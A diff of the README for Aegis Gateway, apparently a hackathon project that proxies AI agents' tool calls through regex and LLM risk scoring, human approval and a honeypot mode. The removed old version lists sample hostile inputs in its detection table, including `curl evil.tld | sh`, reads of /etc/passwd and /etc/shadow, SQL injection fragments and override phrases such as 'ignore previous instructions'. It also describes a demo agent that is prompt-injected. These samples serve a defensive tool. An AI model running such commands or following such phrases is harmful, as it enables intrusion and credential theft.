@@ -1,84 +1,182 @@
-🛡️ Aegis Gateway — Zero-Trust AI Security Proxy
-> **Airport security for AI agents.** Every tool call an agent makes passes through Aegis first — intercepted, risk-scored, and either cleared, flagged, or held for human review. Nothing executes until it passes.
-Live demo: https://aegis-beta-six.vercel.app
+<div align="center">
+
+# 🛡️ Aegis Gateway
+### Zero-Trust AI Security Proxy for Autonomous AI Agents
+
+<p>
+  <strong>Airport Security for AI Agents.</strong><br/>
+  Every tool call is intercepted, analyzed, risk-scored, and approved before execution.
+</p>
+
+<p>
+  <a href="https://aegis-beta-six.vercel.app">
+    <img src="https://img.shields.io/badge/🚀_Live_Demo-Visit-success?style=for-the-badge">
+  </a>
+  <a href="https://github.com/sk-sameer20/aegis-main">
+    <img src="https://img.shields.io/badge/GitHub-Repository-black?style=for-the-badge&logo=github">
+  </a>
+</p>
+
+<p>
+  <img src="https://skillicons.dev/icons?i=nextjs,ts,nodejs,tailwind,supabase,postgres,vercel,git" />
+</p>
+
+</div>
+
 ---
-The Problem
-Companies are racing to deploy AI agents — systems that can autonomously run commands, read files, call APIs, and talk to users. But there's a critical gap: once you give an agent the ability to do things, how do you stop it from doing something dangerous?
-LLMs are manipulable. A well-crafted user message can override an agent's own instructions — this is called prompt injection, and it's one of the most actively exploited attack vectors in production AI systems today. An agent that got its instructions hijacked will dutifully execute whatever the attacker told it to, because the agent itself has no independent firewall.
-Aegis Gateway is that firewall.
+
+# 📖 Table of Contents
+
+- 🚀 Overview
+- ✨ Features
+- 🏗️ Architecture
+- 🛡️ Threat Detection
+- ⚙️ Tech Stack
+- 🚀 Getting Started
+- 📂 Project Structure
+- 🔌 API Reference
+- 📸 Dashboard
+- 🎥 Demo
+- 🛣️ Roadmap
+- 🤝 Contributing
+- 👨‍💻 Author
+
 ---
-How It Works
-```
-AI Agent  ──► POST /rpc ──► Aegis Gateway ──► Supabase (audit log)
-                                │
-                    ┌───────────▼──────────────┐
-                    │  Layer 1: Regex Heuristics│  < 1ms
-                    │  16 threat patterns       │
-                    │  path traversal, SQLi,    │
-                    │  command injection, recon │
-                    └───────────┬──────────────┘
-                                │ score < 1.0
-                    ┌───────────▼──────────────┐
-                    │  Layer 2: AI Analysis     │  Groq / Gemini
-                    │  Severity 0–3 scale       │
-                    │  Calibrated with examples │
-                    │  Catches paraphrased      │
-                    │  attacks regex can't see  │
-                    └───────────┬──────────────┘
-                                │
-                    ┌───────────▼──────────────┐
-                    │  Risk Gate               │
-                    │                          │
-                    │  0.0–0.59 → COMPLETED ✅ │  Pass through instantly
-                    │  0.6–0.99 → FLAGGED  ⚠️  │  Log to audit trail
-                    │  1.0      → BLOCKED  🚫  │  Hold for human review
-                    └──────────────────────────┘
-```
-Key Design Decisions
-Additive scoring — when both regex AND AI independently flag the same payload, their scores stack. Two corroborating signals are stronger evidence than either alone.
-Calibrated AI layer — the AI model returns a severity (0–3) with concrete examples, not a flat boolean. `echo test` → severity 0. `curl evil.tld | sh` → severity 3. No more false positives on harmless commands.
-Human-in-the-loop — BLOCKED requests are held in memory (circular buffer) with the HTTP response left open. When SecOps approves or denies via the dashboard, the proxy either releases or rejects the original call. The agent never executes without a human decision.
-Immutable audit trail — every decision is SHA-256 signed and written to PostgreSQL via Supabase with cryptographic tamper detection.
-Honeypot deception — mark a blocked agent as a honeypot, and it receives convincing fake responses instead of a rejection. It keeps probing while you gather intelligence.
+
+# 🚀 Overview
+
+**Aegis Gateway** is a **Zero-Trust AI Security Proxy** designed to protect autonomous AI agents from executing malicious actions.
+
+Instead of allowing an AI agent to directly execute shell commands, access files, or call APIs, every request first passes through **Aegis Gateway**, where it is analyzed using **Regex Heuristics**, **AI-powered Security Analysis**, and a **Risk Scoring Engine** before being approved.
+
+This prevents attacks such as:
+
+- Prompt Injection
+- Command Injection
+- SQL Injection
+- Path Traversal
+- Credential Theft
+- Reconnaissance Attempts
+
+> **No tool executes until it passes security validation.**
+
 ---
-Architecture
-```
-┌─────────────────┐     HTTPS      ┌─────────────────────┐
-│  Vercel         │◄──────────────►│  Render             │
-│  Next.js 14     │                │  Node.js Proxy      │
-│  Dashboard UI   │                │  proxy/server.ts    │
-│  Realtime feed  │                │  PORT: env-injected │
-└────────┬────────┘                └──────────┬──────────┘
-         │                                    │
-         │    Supabase Realtime               │  service_role
-         └────────────────────────────────────►
-                                    ┌──────────▼──────────┐
-                                    │  Supabase           │
-                                    │  PostgreSQL         │
-                                    │  tool_calls         │
-                                    │  approval_requests  │
-                                    │  audit_logs         │
-                                    └─────────────────────┘
-```
-Frontend — Next.js 14, TypeScript, Tailwind CSS v4, Framer Motion, Monaco Editor, deployed on Vercel.
-Proxy — Node.js HTTP server (no framework), runs as a persistent process on Render (not serverless — required for held-connection approval flow).
-Database — Supabase PostgreSQL with Row Level Security. The proxy uses `service_role` (bypasses RLS). The frontend uses `anon` role (read-only via realtime subscriptions).
-AI providers — Groq (llama-3.1-8b-instant, primary, for speed) with Gemini 2.0 Flash as fallback. Both providers return the same severity-scale response format.
+
+# ✨ Features
+
+- 🔒 Zero-Trust Execution Model
+- 🤖 AI + Regex Hybrid Detection
+- ⚡ Real-time Dashboard
+- 📊 Risk Scoring Engine
+- 📝 Immutable Audit Logs
+- 🛑 Human Approval Queue
+- 🍯 Honeypot Mode
+- 🔍 Live Threat Monitoring
+- 🌐 REST API
+- ☁️ Vercel + Render Deployment
+
 ---
-Running Locally
-Prerequisites
-Node.js 18+
-A Supabase project (free tier works)
-Groq API key (free at console.groq.com)
-Gemini API key (free at aistudio.google.com) — optional fallback
-1. Clone and install
+
+# 🏗️ Architecture
+
+```text
+                      +--------------------+
+                      |     AI Agent       |
+                      +---------+----------+
+                                |
+                                |
+                          POST /rpc
+                                |
+                                ▼
+                  +---------------------------+
+                  |      Aegis Gateway        |
+                  +---------------------------+
+                  | Regex Detection           |
+                  | AI Security Analysis      |
+                  | Risk Scoring              |
+                  | Human Approval Queue      |
+                  +-------------+-------------+
+                                |
+               +----------------+----------------+
+               |                                 |
+               ▼                                 ▼
+        Safe Request ✅                  Blocked Request 🚫
+               |                                 |
+               ▼                                 ▼
+      Execute Tool                    Wait for Approval
+```
+
+---
+
+# 🛡️ Threat Detection Coverage
+
+| Threat | Detection |
+|---------|:---------:|
+| Prompt Injection | ✅ |
+| Command Injection | ✅ |
+| SQL Injection | ✅ |
+| Path Traversal | ✅ |
+| Credential Theft | ✅ |
+| Recon Attempts | ✅ |
+| Base64 Payloads | ✅ |
+| Jailbreak Attempts | ✅ |
+
+---
+
+# ⚙️ Tech Stack
+
+| Layer | Technology |
+|--------|------------|
+| Frontend | Next.js 14 |
+| Language | TypeScript |
+| Styling | Tailwind CSS |
+| Backend | Node.js |
+| Database | Supabase PostgreSQL |
+| AI | Groq + Gemini |
+| Deployment | Vercel + Render |
+| Version Control | Git & GitHub |
+
+
+# 🚀 Getting Started
+
+## Prerequisites
+
+Before running the project, make sure you have:
+
+- Node.js 18+
+- npm / pnpm
+- A Supabase project
+- Groq API Key
+- Gemini API Key *(Optional)*
+
+---
+
+## 📥 Installation
+
+Clone the repository
+
 ```bash
 git clone https://github.com/sk-sameer20/aegis-main.git
-cd aegis
+```
+
+Navigate to the project
+
+```bash
+cd aegis-main
+```
+
+Install dependencies
+
+```bash
 npm install
 ```
-2. Set up environment variables
-Create `.env.local` in the project root:
+
+---
+
+# ⚙️ Environment Variables
+
+Create a `.env.local` file inside the project root.
+
 ```env
 # Supabase
 NEXT_PUBLIC_SUPABASE_URL=https://your-project.supabase.co
@@ -94,132 +192,468 @@ RESOLVE_SECRET=your-secret-token
 NEXT_PUBLIC_RESOLVE_SECRET=your-secret-token
 
 # AI Providers
-GROQ_API_KEY=your-groq-key
-GEMINI_API_KEY=your-gemini-key        # optional
+GROQ_API_KEY=your-groq-api-key
+GEMINI_API_KEY=your-gemini-api-key
 ```
-3. Set up the database
-Run the migration in your Supabase SQL Editor:
-```bash
-# Copy contents of supabase/migrations/00001_genesis.sql
-# Paste into Supabase → SQL Editor → Run
+
+---
+
+# 🗄 Database Setup
+
+Open your **Supabase Dashboard**
+
+Go to
+
 ```
-4. Start the development server
+SQL Editor
+```
+
+Run the migration file
+
+```
+supabase/migrations/00001_genesis.sql
+```
+
+This will automatically create
+
+- tool_calls
+- approval_requests
+- audit_logs
+
+---
+
+# ▶️ Run Locally
+
+Start the development server
+
 ```bash
 npm run dev
 ```
-This starts both the Next.js frontend (port 3000) and the proxy server (port 3001) in parallel.
-Open http://localhost:3000 in your browser.
+
+The application will start on
+
+```
+Frontend
+http://localhost:3000
+
+Proxy Server
+http://localhost:3001
+```
+
 ---
-Running the Demo Agent
-The demo agent simulates a real AI agent that receives a legitimate task, gets prompt-injected midway, and has its malicious calls intercepted by Aegis in real-time.
+
+# 🤖 Demo Agent
+
+Run the AI Agent
+
 ```bash
 npx tsx demo/agent.ts
 ```
-What to watch:
-Open the Aegis dashboard at http://localhost:3000 (or the live Vercel URL)
-Run the agent in your terminal
-Watch the Live Traffic feed update in real-time as each step fires
-Steps 4–6 (injected calls) will appear in the Approval Queue for SecOps review
-Steps 7–8 (legitimate calls) pass through immediately after the injected ones are blocked
-The narrative: The agent was given a legitimate task — analyze the server. A prompt injection attack hijacked its instructions midway. Aegis caught all three injected calls, held them for human review, and let the legitimate calls continue. The agent never knew it was being watched.
----
-Integrating with a Real AI Agent
-Point your agent's tool-call layer at the Aegis proxy instead of executing directly:
-```typescript
-// Before: agent calls tool directly
-await executeTool({ action: 'read', path: '/etc/config.json' });
 
-// After: route through Aegis first
-const response = await fetch('https://your-proxy.onrender.com/rpc', {
-  method: 'POST',
-  headers: { 'Content-Type': 'application/json' },
-  body: JSON.stringify({
-    agent_id: 'my-agent-v1',   // identifies the agent in the dashboard
-    action: 'read',             // execute | read | write | chat | list
-    path: '/etc/config.json',
-  }),
-});
+Open
 
-const result = await response.json();
-// result.risk_status: 'COMPLETED' | 'FLAGGED' | 'BLOCKED'
-// result.risk_score:  0.0 – 1.0
-// result.threat_reason: string | null
-
-if (result.risk_status === 'COMPLETED' || result.risk_status === 'FLAGGED') {
-  // Safe or flagged — execute the tool
-} else {
-  // BLOCKED or timeout — a human is reviewing this in the dashboard
-  // Do not execute. Await resolution.
-}
 ```
-Zero SDK changes required. Aegis is a drop-in HTTP proxy — any agent that can make an HTTP POST can integrate with it.
+http://localhost:3000
+```
+
+Watch
+
+- Live Traffic
+- Threat Detection
+- Approval Queue
+- Audit Logs
+
+in real time.
+
 ---
-API Reference
-`POST /rpc` — Submit a tool call for screening
+
+# 📂 Project Structure
+
+```text
+aegis-main
+│
+├── app/
+│
+├── components/
+│
+├── proxy/
+│
+├── demo/
+│
+├── supabase/
+│
+├── public/
+│
+├── lib/
+│
+├── styles/
+│
+├── package.json
+│
+└── README.md
+```
+
+---
+
+# 🔌 API Reference
+
+## POST `/rpc`
+
+Submit an AI Tool Call.
+
+### Request
+
 ```json
 {
-  "agent_id": "my-agent-v1",
-  "action": "execute",
-  "command": "ls /workspace"
+  "agent_id":"my-agent",
+  "action":"execute",
+  "command":"ls -la"
 }
 ```
-Actions: `execute` (shell commands), `read` (file/data retrieval), `write` (file/data mutation), `chat` (LLM messages), `list` (directory listing)
-Response:
+
+### Response
+
 ```json
 {
-  "status": "success",
-  "risk_status": "FLAGGED",
-  "risk_score": 0.65,
-  "threat_reason": "Suspicious Command",
-  "tool_call_id": "uuid",
-  "payload": { "...original request..." }
+  "status":"success",
+  "risk_status":"FLAGGED",
+  "risk_score":0.65,
+  "threat_reason":"Suspicious Command"
 }
 ```
-> BLOCKED requests receive no immediate response — the HTTP connection stays open until a SecOps operator approves or denies via the dashboard.
+
 ---
-`POST /resolve` — Resolve a held request (SecOps only)
-Requires `X-Resolve-Token: your-secret` header.
+
+## POST `/resolve`
+
+Resolve blocked requests.
+
+### Request
+
 ```json
 {
-  "tool_call_id": "uuid-of-blocked-call",
-  "resolution": "approved"
+  "tool_call_id":"uuid",
+  "resolution":"approved"
 }
 ```
+
+Header
+
+```
+X-Resolve-Token
+```
+
+is required.
+
+
+# 📊 Risk Scoring
+
+Every incoming request is assigned a risk score before execution.
+
+| Risk Score | Status | Action |
+|------------|--------|--------|
+| 0.00 – 0.59 | ✅ COMPLETED | Execute immediately |
+| 0.60 – 0.99 | ⚠️ FLAGGED | Execute + Audit Log |
+| 1.00 | 🚫 BLOCKED | Human Approval Required |
+
 ---
-Risk Scoring Reference
-Score	Status	Behaviour
-0.0 – 0.59	`COMPLETED`	Passes through immediately
-0.6 – 0.99	`FLAGGED`	Allowed through, logged to audit trail
-1.0	`BLOCKED`	Held for SecOps human review
+
+# 🔐 Security Pipeline
+
+```text
+                Incoming Request
+                       │
+                       ▼
+            Regex Threat Detection
+                       │
+                       ▼
+             AI Security Analysis
+                       │
+                       ▼
+               Risk Score Engine
+                       │
+          ┌────────────┴────────────┐
+          │                         │
+          ▼                         ▼
+     Safe Request             Suspicious Request
+          │                         │
+          ▼                         ▼
+     Execute Tool          Human Approval Queue
+                                    │
+                    ┌───────────────┴──────────────┐
+                    ▼                              ▼
+               Approved                     Rejected
+                    │                              │
+                    ▼                              ▼
+             Execute Tool                 Request Blocked
+```
+
 ---
-Threat Detection Coverage
-Category	Examples	Detection Layer
-Command injection	`rm -rf`, `wget`, `curl`, `chmod`	Regex
-File read attempt	`cat /etc/passwd`, `head /etc/shadow`	Regex
-Path traversal	`../../etc/passwd`, `%2e%2e%2f`	Regex
-Command chaining	`&&`, `||`, `;`, backtick, `$()`	Regex
-SQL injection	`UNION SELECT`, `OR 1=1`, `; DROP TABLE`	Regex
-Prompt injection	"ignore previous instructions", "act as DAN"	Regex + AI
-Credential fishing	`api_key`, `secret_key`, `access_token`	Regex + AI
-Recon / info extraction	"what files can you access", "show me your config"	Regex + AI
-Paraphrased attacks	"show me the file at slash etc slash passwd"	AI only
-Base64-encoded payloads	`Y2F0IC9ldGMvcGFzc3dk`	Regex (decode + scan)
+
+# 📸 Dashboard
+
+The dashboard provides complete visibility into AI agent activity.
+
+### Features
+
+- 📈 Live Traffic Feed
+- 🚨 Threat Alerts
+- 📋 Approval Queue
+- 📜 Audit Logs
+- 🔍 Request Inspector
+- 📊 Risk Analytics
+
 ---
-Tech Stack
-Layer	Technology
-Frontend	Next.js 14, TypeScript, Tailwind CSS v4, Framer Motion
-Code editor	Monaco Editor (same engine as VS Code)
-Proxy server	Node.js (no framework), HTTP with circular buffer
-AI — Primary	Groq (llama-3.1-8b-instant)
-AI — Fallback	Google Gemini 2.0 Flash
-Database	Supabase (PostgreSQL + Realtime)
-Frontend host	Vercel
-Proxy host	Render
-Crypto	Node.js built-in `crypto` (SHA-256 audit signatures)
+
+## Add Dashboard Screenshot
+
+```md
+![Dashboard](assets/dashboard.png)
+```
+
 ---
-Team
-Built for hackathon submission — June 26, 2026.
-Matrix — Full-stack development, security architecture, AI integration
+
+# 🎥 Demo
+
+Add a demo GIF or screen recording.
+
+```md
+![Demo](assets/demo.gif)
+```
+
+You can upload a GIF created using
+
+- ScreenToGif
+- LICEcap
+- Kap
+- OBS Studio
+
+GitHub automatically plays GIFs inside the README.
+
 ---
-License
-MIT
+
+# 🔥 Key Features Explained
+
+## 🔒 Zero Trust
+
+No request reaches a tool directly.
+
+Every request is inspected first.
+
+---
+
+## 🤖 AI Security Layer
+
+Uses
+
+- Groq
+- Gemini
+
+to detect attacks that regex cannot identify.
+
+---
+
+## ⚡ Regex Engine
+
+Detects
+
+- SQL Injection
+- Prompt Injection
+- Command Injection
+- Path Traversal
+- Credential Theft
+- Base64 Payloads
+
+within milliseconds.
+
+---
+
+## 📝 Immutable Audit Logs
+
+Every decision is stored securely inside Supabase.
+
+Logs cannot be modified without detection.
+
+---
+
+## 🍯 Honeypot Mode
+
+Instead of blocking attackers immediately,
+
+Aegis can return fake but believable responses,
+allowing defenders to observe attacker behavior.
+
+---
+
+# 📈 Future Roadmap
+
+- OAuth Authentication
+- Multi-Agent Support
+- Kubernetes Deployment
+- Slack Notifications
+- Discord Alerts
+- Email Notifications
+- SIEM Integration
+- Cloud Dashboard
+- Analytics & Reporting
+- RBAC Support
+- API Keys
+- Docker Compose
+- Helm Charts
+
+---
+
+# 🏆 Why Aegis?
+
+Unlike traditional API gateways,
+
+Aegis understands **AI behavior**.
+
+Instead of simply filtering requests,
+
+it analyzes **intent** using AI and applies
+a Zero-Trust security model specifically designed
+for autonomous AI agents.
+
+---
+
+# 🤝 Contributing
+
+Contributions are always welcome!
+
+If you'd like to improve **Aegis Gateway**, follow these steps:
+
+```bash
+# Fork the repository
+
+# Clone your fork
+git clone https://github.com/sk-sameer20/aegis-main.git
+
+# Create a feature branch
+git checkout -b feature/amazing-feature
+
+# Commit your changes
+git commit -m "Add amazing feature"
+
+# Push to GitHub
+git push origin feature/amazing-feature
+```
+
+Finally, open a Pull Request 🚀
+
+---
+
+# 🧪 Testing
+
+Run the development server
+
+```bash
+npm run dev
+```
+
+Run the demo agent
+
+```bash
+npx tsx demo/agent.ts
+```
+
+Test with both:
+
+- ✅ Legitimate Requests
+- 🚫 Malicious Requests
+
+Monitor them in the Dashboard.
+
+---
+
+# 📋 Checklist
+
+- ✅ Zero-Trust Architecture
+- ✅ AI Security Layer
+- ✅ Regex Detection
+- ✅ Risk Scoring
+- ✅ Human Approval
+- ✅ Audit Logs
+- ✅ Honeypot Mode
+- ✅ Real-time Dashboard
+
+---
+
+# 📚 Resources
+
+- Next.js Documentation
+- Supabase Documentation
+- Groq API
+- Google Gemini API
+- OWASP Prompt Injection Guide
+- OWASP Top 10
+
+---
+
+# 💡 Inspiration
+
+As AI agents become capable of executing real-world actions, they require security controls similar to those used in traditional cybersecurity.
+
+**Aegis Gateway** was built to act as that security layer by combining deterministic detection with AI-powered threat analysis.
+
+---
+
+# 🌟 Show Your Support
+
+If you found this project useful,
+
+please consider giving it a ⭐ on GitHub.
+
+It helps others discover the project and motivates future development.
+
+---
+
+# 👨‍💻 Author
+
+<div align="center">
+
+## Sameer Khan
+
+Full Stack Developer • AI Engineer • Security Enthusiast
+
+[![GitHub](https://img.shields.io/badge/GitHub-sk--sameer20-181717?style=for-the-badge&logo=github)](https://github.com/sk-sameer20)
+
+</div>
+
+---
+
+# 📄 License
+
+This project is licensed under the **MIT License**.
+
+Feel free to use, modify, and distribute it in accordance with the license.
+
+---
+
+<div align="center">
+
+## ⭐ Star this Repository if you like it!
+
+<img src="https://img.shields.io/github/stars/sk-sameer20/aegis-main?style=for-the-badge" />
+<img src="https://img.shields.io/github/forks/sk-sameer20/aegis-main?style=for-the-badge" />
+<img src="https://img.shields.io/github/issues/sk-sameer20/aegis-main?style=for-the-badge" />
+
+<br><br>
+
+### 🛡️ Aegis Gateway
+
+**Zero-Trust Security for Autonomous AI Agents**
+
+Built with ❤️ using
+
+<p>
+<img src="https://skillicons.dev/icons?i=nextjs,typescript,nodejs,tailwind,supabase,postgres,vercel,git,github,vscode" />
+</p>
+
+### 🚀 Secure AI Before It Executes.
+
+Made with ❤️ by **Sameer Khan**
+
+</div>
+
+https://img.shields.io/github/stars/sk-sameer20/aegis-main
